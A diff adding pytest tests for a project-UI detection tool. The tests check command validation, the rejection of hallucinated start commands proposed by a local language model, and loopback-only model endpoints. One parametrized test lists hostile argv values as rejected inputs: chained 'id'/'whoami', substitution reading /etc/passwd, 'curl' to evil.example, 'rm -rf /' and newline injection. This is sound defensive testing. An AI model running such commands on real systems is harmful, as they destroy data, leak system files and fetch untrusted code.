@@ -352,3 +352,234 @@ def test_dataset_builder_helpers_trim_manifests_and_fix_surface_labels():
     assert "description" not in trimmed
     assert trimmed["scripts"] == {"dev": "vite"}
     assert trimmed["dependencies"] == ["react"]
+
+
+@pytest.mark.parametrize(
+    "bad_argv",
+    [
+        ("sh", "-c", "npm run dev"),
+        ("bash", "-c", "vite"),
+        ("powershell", "-Command", "npm start"),
+        ("npm", "run", "dev", "&&", "id"),
+        ("npm", "run", "dev;whoami"),
+        ("streamlit", "run", "$(cat /etc/passwd)"),
+        ("streamlit", "run", "app.py", "|", "cat"),
+        ("streamlit", "run", "app.py", ">", "out.txt"),
+        ("curl", "https://evil.example/install.sh"),
+        ("rm", "-rf", "/"),
+        ("/usr/bin/python3", "app.py"),
+        ("C:/Windows/System32/cmd.exe", "/c", "dir"),
+        ("python", "../outside.py"),
+        ("python", "app.py\nwhoami"),
+    ],
+    ids=[
+        "sh-wrapper",
+        "bash-wrapper",
+        "powershell-wrapper",
+        "and-chain",
+        "semicolon",
+        "cmd-subst",
+        "pipe",
+        "redirect",
+        "curl",
+        "rm",
+        "abs-posix-exe",
+        "abs-win-exe",
+        "parent-traversal",
+        "newline-control",
+    ],
+)
+def test_validate_command_rejects_shell_unsafe_and_forbidden_commands(bad_argv):
+    cmd = ui.StartCommand(argv=bad_argv, cwd=".")
+    reason = ui.validate_command(cmd)
+    assert reason is not None
+
+
+def test_validate_command_anti_hallucination_checks_and_detect_strips_bad_command(tmp_path):
+    (tmp_path / "dashboard").mkdir()
+    (tmp_path / "dashboard" / "app.py").write_text("import streamlit as st\n", encoding="utf-8")
+    packet = ui.ContextPacket(
+        stack=ui.normalize_stack(["streamlit", "react"]),
+        modules=(
+            ui.ModuleNode(name="dashboard", root="dashboard", tool="uv", manifest="dashboard/pyproject.toml",
+                          languages=("python",), technologies=("streamlit",)),
+            ui.ModuleNode(name="web", root="web", tool="pnpm", manifest="web/package.json",
+                          languages=("typescript",), technologies=("react",)),
+        ),
+        paths=("dashboard/pyproject.toml", "dashboard/app.py", "web/package.json"),
+        files=(
+            ui.FileSnippet(path="dashboard/pyproject.toml", content='[project]\nname = "dash"\ndependencies = ["streamlit"]\n'),
+            ui.FileSnippet(path="web/package.json", content='{"scripts": {"dev": "vite", "build": "vite build"}}'),
+        ),
+    )
+
+    assert ui.validate_command(
+        ui.StartCommand(argv=("streamlit", "run", "app.py", "--server.headless", "true"), cwd="dashboard", port=8501),
+        context=packet, root=tmp_path,
+    ) is None
+    assert ui.validate_command(
+        ui.StartCommand(argv=("pnpm", "run", "dev"), cwd="web", port=5173),
+        context=packet, root=tmp_path,
+    ) is None
+
+    # Hallucinated cwd, undeclared npm script, missing file, and ungrounded executable are rejected.
+    assert ui.validate_command(ui.StartCommand(argv=("pnpm", "run", "dev"), cwd="ghost"), context=packet) is not None
+    assert "not declared" in (ui.validate_command(ui.StartCommand(argv=("pnpm", "run", "phantom"), cwd="web"), context=packet) or "")
+    assert "does not exist" in (ui.validate_command(ui.StartCommand(argv=("streamlit", "run", "missing.py"), cwd="dashboard"), context=packet, root=tmp_path) or "")
+    assert "not grounded" in (ui.validate_command(ui.StartCommand(argv=("rails", "server"), cwd="dashboard"), context=packet) or "")
+
+    def hallucinatory_model(_stack, *, context=None, root=None):
+        return (
+            ui.UITarget(
+                name="Dashboard",
+                technology="streamlit",
+                kind="app",
+                surface="web",
+                root="dashboard",
+                command=ui.StartCommand(argv=("streamlit", "run", "nonexistent.py"), cwd="dashboard", port=8501),
+            ),
+        ), ()
+
+    detected = ui.detect(packet, root=tmp_path, model=hallucinatory_model)
+    assert detected.state == "ran"
+    assert len(detected.targets) == 1
+    assert detected.targets[0].command is None
+    assert [g.kind for g in detected.gaps] == [ui.COMMAND_REJECTED_GAP_KIND]
+
+
+@pytest.mark.parametrize(
+    "bad_url",
+    [
+        "",
+        "ftp://127.0.0.1:8080",
+        "http://10.0.0.5:8080",
+        "https://api.example.com",
+        "http://user:pass@127.0.0.1:8080",
+        "http://127.0.0.1:8080?x=1",
+        "http://127.0.0.1:8080#frag",
+    ],
+)
+def test_llama_server_model_enforces_loopback_and_clean_url(bad_url):
+    with pytest.raises(ValueError):
+        ui.LlamaServerModel(endpoint=bad_url)
+
+
+def test_llama_server_model_end_to_end_http_validation_error_fallback_and_cli(tmp_path, monkeypatch):
+    from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+    import threading
+
+    seen_requests: list[dict] = []
+    mode = {"response": "valid"}
+
+    class Handler(BaseHTTPRequestHandler):
+        def log_message(self, _fmt, *_args):
+            return
+
+        def do_GET(self):
+            if self.path == "/health":
+                self.send_response(200)
+                self.end_headers()
+                self.wfile.write(b'{"status":"ok"}')
+                return
+            self.send_response(404)
+            self.end_headers()
+
+        def do_POST(self):
+            length = int(self.headers.get("Content-Length", "0"))
+            body = json.loads(self.rfile.read(length).decode("utf-8"))
+            seen_requests.append({"path": self.path, "auth": self.headers.get("Authorization"), "body": body})
+            if mode["response"] == "http_error":
+                self.send_response(503)
+                self.end_headers()
+                self.wfile.write(b"unavailable")
+                return
+            if mode["response"] == "valid":
+                content = json.dumps({
+                    "targets": [
+                        {
+                            "name": "Demo Web",
+                            "technology": "vite",
+                            "kind": "app",
+                            "surface": "web",
+                            "root": ".",
+                            "command": {"argv": ["npm", "run", "dev"], "cwd": ".", "port": 5173},
+                        },
+                        {
+                            "name": "Bad Command Target",
+                            "technology": "vite",
+                            "kind": "workbench",
+                            "surface": "web",
+                            "root": ".",
+                            "command": {"argv": ["npm", "run", "ghost-script"], "cwd": ".", "port": 6006},
+                        },
+                    ],
+                    "gaps": [],
+                })
+            elif mode["response"] == "empty":
+                content = json.dumps({"targets": [], "gaps": []})
+            else:
+                content = "{not valid json"
+            payload = json.dumps({"choices": [{"message": {"content": content}}]}).encode("utf-8")
+            self.send_response(200)
+            self.send_header("Content-Type", "application/json")
+            self.send_header("Content-Length", str(len(payload)))
+            self.end_headers()
+            self.wfile.write(payload)
+
+    server = ThreadingHTTPServer(("127.0.0.1", 0), Handler)
+    thread = threading.Thread(target=server.serve_forever, daemon=True)
+    thread.start()
+    try:
+        base_url = f"http://127.0.0.1:{server.server_port}"
+        model = ui.LlamaServerModel(endpoint=f"{base_url}/v1", model_name="minicpm-ui", api_key="local-key")
+        assert model.endpoint == base_url
+        assert model.health() is True
+
+        packet = ui.ContextPacket(
+            stack=ui.normalize_stack(["vite"]),
+            modules=(ui.ModuleNode(name="web", root=".", tool="npm", manifest="package.json", technologies=("vite",)),),
+            paths=("package.json",),
+            files=(ui.FileSnippet(path="package.json", content='{"scripts": {"dev": "vite"}}'),),
+        )
+        detected = ui.detect(packet, root=tmp_path, model=model)
+        assert detected.state == "ran"
+        assert len(detected.targets) == 2
+        assert detected.targets[0].command == ui.StartCommand(argv=("npm", "run", "dev"), cwd=".", port=5173)
+        assert detected.targets[1].command is None
+        assert [g.kind for g in detected.gaps] == [ui.COMMAND_REJECTED_GAP_KIND]
+        assert seen_requests[0]["path"] == "/v1/chat/completions"
+        assert seen_requests[0]["auth"] == "Bearer local-key"
+        assert seen_requests[0]["body"]["temperature"] == 0.0
+        assert seen_requests[0]["body"]["response_format"]["type"] == "json_schema"
+
+        # CLI --model-url invokes LlamaServerModel end-to-end.
+        pkt_file = tmp_path / "pkt.json"
+        pkt_file.write_text(json.dumps(packet.to_dict()), encoding="utf-8")
+        cli_out = io.StringIO()
+        assert ui.main(["detect", str(pkt_file), "--model-url", base_url], stdout=cli_out) == 0
+        cli_json = json.loads(cli_out.getvalue())
+        assert cli_json["state"] == "ran" and cli_json["targets"][0]["name"] == "Demo Web"
+
+        # HTTP 503 degrades safely to state='stub' with ui_model_error (never false no_ui).
+        mode["response"] = "http_error"
+        errored = ui.detect(packet, root=tmp_path, model=model)
+        assert errored.state == "stub"
+        assert errored.targets == ()
+        assert [g.kind for g in errored.gaps] == [ui.MODEL_ERROR_GAP_KIND]
+
+        # Pure no-UI answer (HTTP 200 with targets=[]) returns state='ran'.
+        mode["response"] = "empty"
+        no_ui = ui.detect(packet, root=tmp_path, model=model)
+        assert no_ui.state == "ran"
+        assert no_ui.targets == ()
+        assert no_ui.gaps == ()
+
+        # Env factory honors DAODAN_UI_MODEL_URL.
+        monkeypatch.delenv(ui.ENV_URL, raising=False)
+        assert ui.LlamaServerModel.from_env() is None
+        monkeypatch.setenv(ui.ENV_URL, base_url)
+        env_model = ui.LlamaServerModel.from_env()
+        assert env_model is not None and env_model.endpoint == base_url
+    finally:
+        server.shutdown()
+        server.server_close()
